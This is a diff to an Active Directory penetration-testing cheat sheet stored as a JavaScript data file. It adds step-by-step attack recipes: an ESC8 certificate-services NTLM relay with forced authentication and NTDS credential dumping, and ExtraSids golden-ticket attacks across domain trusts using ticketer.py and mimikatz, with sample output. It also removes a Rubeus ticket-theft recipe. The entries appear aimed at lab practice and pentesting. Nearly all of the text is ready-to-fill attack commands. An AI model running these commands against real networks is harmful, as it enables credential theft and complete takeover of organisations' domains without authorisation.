@@ -94,41 +94,6 @@ getnthash.py -key <aes-hash> {{DOMAIN}}.{{ROOTDNS}}/<targetAccount>
         chapter: "2. Ticket attacks",
         chapter_commands: [
             {
-                "title": "generate TGT ticket with Rubeus",
-                "explanation": "Use 'rubeus.exe' to retrieving a usable TGT ticket from a compromised account and authenticating with Kerberos from the attacker machine.",
-                "language": bash,
-                "command": "./Rubeus.exe # tgtdeleg /nowrap - retrieve TGT ticket for the current user",
-                "command_variation": `##### REQUIREMENTS:
-- Rubeus.exe must be available on the target host
-- Shell access to the target host
-
-##### START exploitation
-
-# 1. execute rubeus, retrieve the TGT of the current user
-.\\Rubeus.exe tgtdeleg /nowrap
-
-# 2. copy the content from the terminal and save it to the file "ticket.enc.kirbi" by hand
-...
-
-# 3. cat the content, base64 decode it, save it as "ticket.dec.kirbi"
-cat ticket.enc.kirbi | base64 -d > ticket.dec.kirbi
-
-# 4. use ticketConverter.py to create the .ccache file
-ticketConverter.py ticket.dec.kirbi ticket.ccache
-
-# 5. use it for kerberos authentication
-EXPORT KRB5CCNAME=$(pwd)/ticket.ccache
-
-# 6.  use klist to verify the ticket
-klist ticket.ccache
-
-# 7. authenticate to the target service using the TGT ticket
-psexec.py -k {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
-secretsdump.py -k {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
-
-##### END exploitation`
-            },
-            {
                 "title": "Silver ticket attack",
                 "explanation": "Use 'ticketer.py' to retrieve a silver ticket as the 'service administrator user'",
                 "language": bash,
@@ -439,6 +404,39 @@ certipy auth -pfx administrator.pfx
 ##### END EXPLOITATION`
                     },
                     {
+                        "description": "ESC8",
+                        "command": `##### REQUIREMENTS:
+# it is verified that the CA is vulnerable to the ESC8 template attack, utilizing the following command:
+certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {{RHOST}} -vulnerable -enabled
+
+##### reference:
+# https://www.thehacker.recipes/ad/movement/adcs/unsigned-endpoints#web-endpoint-esc8
+# https://www.vaadata.com/en/blog/ad-cs-security-understanding-and-exploiting-esc-techniques/#aioseo-esc8-ntlm-relay-on-ad-cs-web-enrolment
+
+##### START exploitation
+
+# 1. setup a relay, use "DomainController" template if the relayed principal is a DC.  
+sudo ntlmrelayx.py -debug -smb2support --target http://{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}/certsrv/certfnsh.asp --adcs --template DomainController
+
+# 2. start the coercion
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M coerce_plus LISTENER={{LHOST}} METHOD=All
+
+# 3. copy the base64 encoded file and save it as base64_encoded.pfx
+...
+
+# 4. decode the .pfx file
+cat base64_encoded.pfx | base64 -d > dc.pfx
+
+# 5. utilize the .pfx file in order to authenticate/ drop the ntds
+nxc smb {{RHOST}} --pfx-cert dc.pfx -u <TARGET_USER> --ntds
+
+## ALTERNATIVE ## 
+# 6. alternatively, use gettgtpkinit.py to transform the .pfx file to a .ccache file
+gettgtpkinit.py -cert-pfx 'dc.pfx' '{{DOMAIN}}'.'{{ROOTDNS}}'/'ACADEMY-EA-DC01$' 'dc01.ccache' -dc-ip {{RHOST}}
+
+##### END EXPLOITATION`
+                    },
+                    {
                         "description": "ESC16",
                         "command": `##### REQUIREMENTS:
 # it is verified that the CA is vulnerable to the ESC16 template attack, utilizing the following command (certipy v5.02 or above is needed for ESC16):
@@ -514,7 +512,111 @@ evil-winrm -i {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -u tempUserG -p DiffPword951
         ]
     },
     {
-        chapter: "4. Miscellaneous attacks",
+        chapter: "4. Domain trust attacks",
+        chapter_commands: [
+            {
+                "title": "ExtraSids attack (RaiseChild/ SidHistory)",
+                "explanation": "Obtain Domain Admin on Domain A via Domain B",
+                "language": bash,
+                "command": "ExtraSids # also known as: raisechild, sidhistory",
+                "command_variation": ``,
+                "command_list": [
+                    {
+                        "description": "ExtraSids attack (quick)",
+                        "command": `# 1. nxc (parent > child || child > parent)
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M raisechild
+
+# impacket RaiseChild.py (needs connection to both)
+raiseChild.py '{{CHILDDOMAIN}}'.'{{DOMAIN}}'.'{{ROOTDNS}}'/'{{USERNAME}}':'{{PASSWORD}}' -w golden_ticket.ccache
+`
+                    },
+                    {
+                        "description": "Exploit on Linux",
+                        "command": `##### REQUIREMENTS:
+# - The KRBTGT hash for the child domain
+# - The SID for the child domain
+# - The name of a target user in the child domain (does not need to exist!)
+# - The FQDN of the child domain.
+# - The SID of the Enterprise Admins group of the root domain.
+
+##### START EXPLOITATION
+# 1. Gather the required ingredients (child domain)
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --ntds | grep -i krbtgt
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --get-sid
+hacker
+{{CHILDDOMAIN}}.{{DOMAIN}}.{{ROOTDNS}}
+
+# 1B. Gather the required ingredients (parent domain)
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d {{CHILDDOMAIN}}.{{DOMAIN}}.{{ROOTDNS}} --get-sid
+
+# 2. Use ticketer.py to generate a golden ticket
+ticketer.py -nthash {{HASH}} -domain {{CHILDDOMAIN}}.{{DOMAIN}}.{{ROOTDNS}} -domain-sid {{CHILDSID}} -extra-sid {{DOMAIN-SID}}-519 hacker
+
+<...>
+[*] Signing/Encrypting final ticket
+[*]     PAC_SERVER_CHECKSUM
+[*]     PAC_PRIVSVR_CHECKSUM
+[*]     EncTicketPart
+[*]     EncASRepPart
+[*] Saving ticket in hacker.ccache
+
+# 3. Use the ticket
+export KRB5CCNAME=$(pwd)/hacker.ccache
+nxc smb {{RHOST}} --use-kcache
+
+##### END EXPLOITATION`
+                    },
+                    {
+                        "description": "Exploit on Windows",
+                        "command": `##### REQUIREMENTS:
+# - The KRBTGT hash for the child domain
+# - The SID for the child domain
+# - The name of a target user in the child domain (does not need to exist!)
+# - The FQDN of the child domain.
+# - The SID of the Enterprise Admins group of the root domain.
+
+##### START EXPLOITATION
+# 1. Gather the required ingredients (child domain)
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --ntds | grep -i krbtgt
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --get-sid
+hacker
+{{CHILDDOMAIN}}.{{DOMAIN}}.{{ROOTDNS}}
+
+# 1B. Gather the required ingredients (parent domain)
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d {{CHILDDOMAIN}}.{{DOMAIN}}.{{ROOTDNS}} --get-sid
+
+# 2. With the gathered ingredients, use mimikatz.exe on the child DC to gather a golden ticket # VANAF HIER VERDER ###############
+.\\mimikatz.exe
+
+# within mimikatz (519 for enterprise admin)
+kerberos::golden /user:hacker /domain:{{CHILDDOMAIN}}.{{DOMAIN}}.{{ROOTDNS}} /sid:{{CHILDSID}} /krbtgt:{{HASH}} /sids:{{DOMAIN-SID}}-519 /ptt
+
+<...>
+ * KrbCred generated
+
+Golden ticket for 'hacker @ {{CHILDDOMAIN}}.{{DOMAIN}}.{{ROOTDNS}}' successfully submitted for current session
+
+# 3. Leave the mimikatz session, then list contents on the parent DC
+PS C:\\tools\\mimikatz\\x64> ls \\\\{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}\\c$
+
+
+    Directory: \\\\ACADEMY-EA-DC01.inlanefreight.local\\c$
+
+
+Mode              LastWriteTime         \t\t\t\tName
+----                \t-------------         \t\t\t\t\t------
+d-----        \t3/31/2022  \t12:34 PM               \tDepartment Shares
+d-----        \t4/7/2022   \t2:31 PM                \t\tExtraSids
+d-----        \t9/15/2018  \t12:19 AM               \tPerfLogs
+
+##### END EXPLOITATION`
+                    },
+                ]
+            },
+        ]
+    },
+    {
+        chapter: "5. Miscellaneous attacks",
         chapter_commands: [
             {
                 "title": "Read .vhd/ .vhdx SAM hashes",
@@ -808,7 +910,7 @@ impacket-getST -spn 'HTTP/WEB01.pirate.htb' -impersonate "administrator" 'pirate
         ]
     },
     {
-        chapter: "5. C2 framework: sliver",
+        chapter: "6. C2 framework: sliver",
         chapter_commands: [
             {
                 "title": "Utilizing 'sliver' C2 framework",
